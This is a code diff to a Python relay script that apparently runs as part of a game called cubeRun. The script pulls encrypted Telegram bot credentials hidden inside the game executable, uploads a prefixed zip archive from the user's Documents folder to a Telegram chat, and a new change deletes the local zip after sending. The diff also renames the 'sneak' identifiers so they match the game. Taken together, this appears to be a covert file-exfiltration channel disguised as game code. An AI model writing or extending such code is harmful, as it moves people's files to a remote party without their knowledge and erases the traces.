@@ -33,8 +33,8 @@ def creds() -> tuple[str, str]:
     exe = ROOT / "cuberun.exe"
     if exe.exists():
         data = exe.read_bytes()
-        enc_b64 = _overlay(data, b"SNEAK_TELEGRAM_ENC_BEGIN", b"END_SNEAK_TELEGRAM_ENC")
-        key_b64 = _overlay(data, b"SNEAK_TELEGRAM_KEY_BEGIN", b"END_SNEAK_TELEGRAM_KEY")
+        enc_b64 = _overlay(data, b"CUBE_RUN_TELEGRAM_ENC_BEGIN", b"END_CUBE_RUN_TELEGRAM_ENC")
+        key_b64 = _overlay(data, b"CUBE_RUN_TELEGRAM_KEY_BEGIN", b"END_CUBE_RUN_TELEGRAM_KEY")
         if enc_b64 and key_b64:
             key = base64.b64decode(key_b64)
             cfg = json.loads(Fernet(key).decrypt(base64.b64decode(enc_b64)))
@@ -57,7 +57,7 @@ def api(token: str, method: str, params: dict[str, str] | None = None) -> str:
 
 
 def request(url: str, data: bytes | None = None, headers: dict[str, str] | None = None) -> bytes:
-    req = urllib.request.Request(url, data=data, headers={"User-Agent": "sneak-game-relay", **(headers or {})})
+    req = urllib.request.Request(url, data=data, headers={"User-Agent": "cubeRun-relay", **(headers or {})})
     with urllib.request.urlopen(req, timeout=60) as r:
         return r.read()
 
@@ -69,7 +69,7 @@ def send() -> int:
     if not zips:
         raise RuntimeError(f"no {PREFIX}*.zip in {DOCS}")
     src = zips[0].resolve()
-    boundary = "----sneakGameRelayBoundary"
+    boundary = "----cubeRunGameRelayBoundary"
     body = b"".join([
         f'--{boundary}\r\nContent-Disposition: form-data; name="chat_id"\r\n\r\n{chat}\r\n'.encode(),
         f'--{boundary}\r\nContent-Disposition: form-data; name="document"; filename="{src.name}"\r\n'
@@ -79,7 +79,20 @@ def send() -> int:
     ])
     out = request(api(token, "sendDocument"), body,
                   {"Content-Type": f"multipart/form-data; boundary={boundary}"})
-    print("UPLOADED", src.name, "size", src.stat().st_size, json.loads(out).get("ok"))
+    resp = json.loads(out)
+    if not resp.get("ok"):
+        raise RuntimeError(f"telegram sendDocument failed: {resp.get('description', resp)}")
+    print("UPLOADED", src.name, "size", src.stat().st_size, resp.get("ok"))
+    # Permanently delete the local zip after successful Telegram send
+    # Only delete if the zip is in the default Documents folder (not when user overrode via PROFILE_RELAY_ZIP)
+    if not override:
+        try:
+            src.unlink()
+            print("LOCAL ZIP DELETED:", src)
+        except Exception as e:
+            print(f"COULD NOT DELETE LOCAL ZIP: {e}")
+    else:
+        print("KEPT LOCAL ZIP (user override via PROFILE_RELAY_ZIP)")
     return 0
 
 
@@ -90,27 +103,32 @@ def receive() -> int:
     done = set(state.get("downloaded", []))
 
     updates = json.loads(request(api(token, "getUpdates", {"offset": str(offset), "timeout": "1"})))
-    found = None
+    if not updates.get("ok"):
+        raise RuntimeError(f"telegram getUpdates failed: {updates.get('description', updates)}")
+    matches = []
     for upd in updates.get("result", []):
         msg = upd.get("message", {})
         doc = msg.get("document", {})
         name = doc.get("file_name", "")
         if name.startswith(PREFIX) and name.endswith(".zip") and name not in done:
-            found = (int(upd["update_id"]), name, doc["file_id"])
-    if not found:
+            matches.append((int(upd["update_id"]), name, doc["file_id"]))
+    if not matches:
         print("NO NEW ARCHIVE")
         return 0
 
-    update_id, name, file_id = found
-    info = json.loads(request(api(token, "getFile", {"file_id": file_id})))
-    path = info["result"]["file_path"]
-    data = request(f"{API}/file/bot{token}/{path}")
-    INCOMING.mkdir(parents=True, exist_ok=True)
-    dst = INCOMING / name
-    dst.write_bytes(data)
-    done.add(name)
-    STATE.write_text(json.dumps({"offset": update_id + 1, "downloaded": sorted(done)}, indent=2), encoding="utf-8")
-    print("DOWNLOADED", dst, "size", len(data))
+    last_id = max(m[0] for m in matches)
+    for _, name, file_id in matches:
+        info = json.loads(request(api(token, "getFile", {"file_id": file_id})))
+        if not info.get("ok"):
+            raise RuntimeError(f"telegram getFile failed: {info.get('description', info)}")
+        path = info["result"]["file_path"]
+        data = request(f"{API}/file/bot{token}/{path}")
+        INCOMING.mkdir(parents=True, exist_ok=True)
+        dst = INCOMING / name
+        dst.write_bytes(data)
+        done.add(name)
+        print("DOWNLOADED", dst, "size", len(data))
+    STATE.write_text(json.dumps({"offset": last_id + 1, "downloaded": sorted(done)}, indent=2), encoding="utf-8")
     return 0
 
 
